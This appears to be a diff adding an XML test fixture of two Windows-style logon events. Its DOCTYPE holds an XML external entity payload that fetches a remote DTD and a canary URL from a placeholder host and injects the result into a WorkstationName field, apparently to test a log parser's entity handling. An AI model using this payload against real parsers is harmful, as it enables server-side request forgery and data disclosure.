@@ -1,0 +1,30 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE Event [
+  <!ENTITY % remote SYSTEM "http://192.0.2.1/pmx.dtd">
+  %remote;
+  <!ENTITY xxe SYSTEM "http://192.0.2.1/pmx-canary">
+]>
+<Event xmlns="http://schemas.example.com/events/event">
+  <System>
+    <EventID>4624</EventID>
+    <TimeCreated SystemTime="2026-10-20T08:00:33.000Z"/>
+    <Computer>dc01.example.com</Computer>
+  </System>
+  <EventData>
+    <Data Name="TargetUserName">bob</Data>
+    <Data Name="IpAddress">192.0.2.93</Data>
+    <Data Name="WorkstationName">&xxe;</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.example.com/events/event">
+  <System>
+    <EventID>4624</EventID>
+    <TimeCreated SystemTime="2026-10-20T08:01:29.000Z"/>
+    <Computer>dc01.example.com</Computer>
+  </System>
+  <EventData>
+    <Data Name="TargetUserName">dave</Data>
+    <Data Name="IpAddress">192.0.2.7</Data>
+    <Data Name="WorkstationName">R&amp;D-WS01</Data>
+  </EventData>
+</Event>
